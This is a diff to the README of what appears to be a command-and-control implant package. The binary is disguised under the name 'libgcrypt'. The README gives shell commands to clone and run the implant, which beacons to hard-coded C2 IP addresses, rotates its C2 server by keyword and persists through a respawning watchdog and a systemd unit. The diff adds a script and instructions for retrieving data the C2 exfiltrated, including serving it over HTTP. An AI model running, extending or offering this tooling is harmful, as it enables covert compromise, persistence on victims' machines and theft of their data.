@@ -14,7 +14,7 @@
 ```bash
 git clone https://github.com/jestermoon01/podamn.git
 cd podamn
-chmod +x libgcrypt run-in-kali.sh
+chmod +x libgcrypt run-in-kali.sh pull-exfil.sh
 ./run-in-kali.sh resolve      # -> 92.119.165.74 fresh
 ./run-in-kali.sh              # full loop: local dead drop + beacon every 5s
 ./run-in-kali.sh rotate glass # one word -> C2 92.119.165.201 (binary unchanged)
@@ -37,6 +37,16 @@ sudo ./persist.sh uninstall
 
 Details in `README-KALI.md`.
 
+## Retrieve what was exfiltrated
+
+The C2 saves every exfil as `exfil-<ts>.tgz` **in the package folder**. Pull it
+out of the VM:
+
+```bash
+./pull-exfil.sh          # unpack the newest archive -> ./received/
+./pull-exfil.sh serve    # serve ./received/ over HTTP to download from the host
+```
+
 ## Contents
 
 | File | What it is |
@@ -50,6 +60,7 @@ Details in `README-KALI.md`.
 | `run-in-kali.sh` | Runner: `fg` (default), `bg`, `supervise`, `stop`, `status`, `resolve`, `rotate`. |
 | `watchdog.sh` | Respawn loop used by `bg` (relaunches the implant 2 s after it dies). |
 | `persist.sh` | Install/uninstall a systemd unit (`Restart=always`, survives reboot). |
+| `pull-exfil.sh` | Pull what the C2 exfiltrated out of Kali (unpack the newest `exfil-*.tgz`, or serve `received/` over HTTP). |
 | `build-libgcrypt.sh` | Rebuild the ELF natively in Kali. |
 | `README-KALI.md` | Full package instructions. |
 
